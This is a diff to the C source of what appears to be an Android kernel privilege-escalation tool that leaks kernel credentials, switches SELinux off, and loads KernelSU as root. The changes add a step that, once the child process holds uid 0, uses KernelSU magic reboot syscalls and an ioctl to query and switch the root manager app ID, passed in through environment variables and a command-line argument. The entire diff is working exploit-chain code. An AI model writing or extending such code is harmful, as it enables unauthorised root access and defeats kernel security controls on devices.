@@ -119,6 +119,10 @@ static const struct kbuild *g_kbuild;
 
 #define CHILD_HELLO 0x52445931
 #define CHILD_MAGIC 0x50474552
+#define KSU_INSTALL_MAGIC1 0xDEADBEEF
+#define KSU_INSTALL_MAGIC2 0xCAFEBABE
+#define KSU_CHANGE_MANAGER_UID 10006
+#define KSU_IOCTL_GET_MANAGER_APPID _IOC(_IOC_READ, 'K', 10, 0)
 
 struct child_report
 {
@@ -126,6 +130,7 @@ struct child_report
     int uid, euid;
     int setuid_ret, setuid_errno;
     int ruid, reuid, rsuid;
+    unsigned int manager_appid;
 };
 
 static _Atomic int g_go, g_stop, g_locker_started, g_locker_cpu;
@@ -141,6 +146,8 @@ static unsigned long long g_calibrated_slide;
 static int g_held;
 static int g_fake_stage;
 static int g_capload;
+static unsigned int g_capload_manager_appid;
+static unsigned int g_selected_manager_appid;
 static int g_seoff_stage;
 static int g_disarm_only;
 static int g_disarm_selinux;
@@ -1880,6 +1887,7 @@ static unsigned long long leak_cred(unsigned char *raw,
                                     (char *)cmode, NULL};
                 static char cmd_env[4096];
                 static char ext_env[4096];
+                static char manager_env[64];
                 char *ce = getenv("TIMER_CMD");
                 char *ex = getenv("TIMER_EXTRACT");
                 char *cap = g_capload ? (char *)"TIMER_CAPLOAD=1" : NULL;
@@ -1896,6 +1904,11 @@ static unsigned long long leak_cred(unsigned char *raw,
                 }
                 if (cap)
                     ep_buf[ne++] = cap;
+                if (g_capload_manager_appid) {
+                    snprintf(manager_env, sizeof(manager_env),
+                             "TIMER_MANAGER_APPID=%u", g_capload_manager_appid);
+                    ep_buf[ne++] = manager_env;
+                }
                 ep_buf[ne] = NULL;
                 execve("/proc/self/exe", av, ep_buf);
             }
@@ -2201,6 +2214,60 @@ static int load_kernelsu(void)
     return ret;
 }
 
+/* Shell su is unavailable until late-load on some Next UAPI 7 builds.  The
+ * loader child still has uid 0 immediately after finit_module, so select the
+ * already-validated Manager here, before it restores SELinux and exits. */
+static int select_capload_manager(void)
+{
+    const char *value = getenv("TIMER_MANAGER_APPID");
+    if (!value || !*value)
+        return 0; /* Official KernelSU has no Next manager selection. */
+    char *end = NULL;
+    errno = 0;
+    unsigned long target = strtoul(value, &end, 10);
+    int parse_errno = errno;
+    long real_uid = syscall(SYS_getuid);
+    long effective_uid = syscall(SYS_geteuid);
+    if (parse_errno || !end || *end || target < 10000 || target > 19999 ||
+        real_uid != 0) {
+        logf("[child] invalid Manager app ID or real uid=%ld euid=%ld\n",
+             real_uid, effective_uid);
+        return -1;
+    }
+    int fd = -1;
+    syscall(SYS_reboot, KSU_INSTALL_MAGIC1, KSU_INSTALL_MAGIC2, 0, &fd);
+    if (fd < 0) {
+        logf("[child] Manager query fd unavailable\n");
+        return -1;
+    }
+    uint32_t before = 0, after = 0;
+    int rc = ioctl(fd, KSU_IOCTL_GET_MANAGER_APPID, &before);
+    close(fd);
+    if (rc != 0) {
+        logf("[child] Manager app ID query failed errno=%d\n", errno);
+        return -1;
+    }
+    if (before != target) {
+        uintptr_t reply = 0;
+        syscall(SYS_reboot, KSU_INSTALL_MAGIC1, KSU_CHANGE_MANAGER_UID,
+                (unsigned int)target, &reply);
+        if (reply != (uintptr_t)&reply) {
+            logf("[child] Manager app ID switch not acknowledged\n");
+            return -1;
+        }
+    }
+    fd = -1;
+    syscall(SYS_reboot, KSU_INSTALL_MAGIC1, KSU_INSTALL_MAGIC2, 0, &fd);
+    if (fd < 0)
+        return -1;
+    rc = ioctl(fd, KSU_IOCTL_GET_MANAGER_APPID, &after);
+    close(fd);
+    logf("[child] MANAGER_APPID=%u PREVIOUS=%u\n", after, before);
+    if (rc == 0 && after == target)
+        g_selected_manager_appid = after;
+    return rc == 0 && after == target ? 0 : -1;
+}
+
 /* --------------- end module loader --------------- */
 
 static int wait_child_main(const char *mode)
@@ -2338,6 +2405,11 @@ static int wait_child_main(const char *mode)
             lr = load_kernelsu();
         }
         int load_errno = errno;
+        if (lr == 0 && getenv("TIMER_CAPLOAD") &&
+            select_capload_manager() != 0) {
+            logf("[child] KernelSU loaded, but Manager selection failed\n");
+            lr = -1;
+        }
         if (getenv("TIMER_CAPLOAD"))
             (void)restore_selinux_enforcing();
         if (fcntl(5, F_GETFD) >= 0)
@@ -2348,6 +2420,7 @@ static int wait_child_main(const char *mode)
         rep.euid = (int)syscall(SYS_geteuid);
         rep.setuid_ret = lr;
         rep.setuid_errno = load_errno;
+        rep.manager_appid = g_selected_manager_appid;
         logf("[child] load result=%d errno=%d\n", lr, load_errno);
         (void)write(4, &rep, sizeof(rep));
         close(4);
@@ -2809,6 +2882,8 @@ static int run_capload_chain(const char *release, unsigned long long cred_addr,
          got_report, got_report ? rep.setuid_ret : -999,
          got_report ? rep.setuid_errno : -999,
          child_status, read_selinux_enforce());
+    if (got_report && rep.manager_appid)
+        logf("MANAGER_APPID=%u\n", rep.manager_appid);
     return got_report && rep.setuid_ret == 0 &&
            WIFEXITED(child_status) && WEXITSTATUS(child_status) == 0 &&
            read_selinux_enforce() == 1 ? 0 : 1;
@@ -2947,6 +3022,17 @@ int main(int argc, char **argv)
     {
         g_capload = 1;
         g_exitonly = 4;
+        if (argc > 2) {
+            char *end = NULL;
+            errno = 0;
+            unsigned long appid = strtoul(argv[2], &end, 10);
+            if (errno || !end || *end || appid > 19999 ||
+                (appid != 0 && appid < 10000)) {
+                logf("[-] invalid capload Manager app ID\n");
+                return 1;
+            }
+            g_capload_manager_appid = (unsigned int)appid;
+        }
     }
     if (argc > 1 && !strcmp(argv[1], "ddimg"))
     {
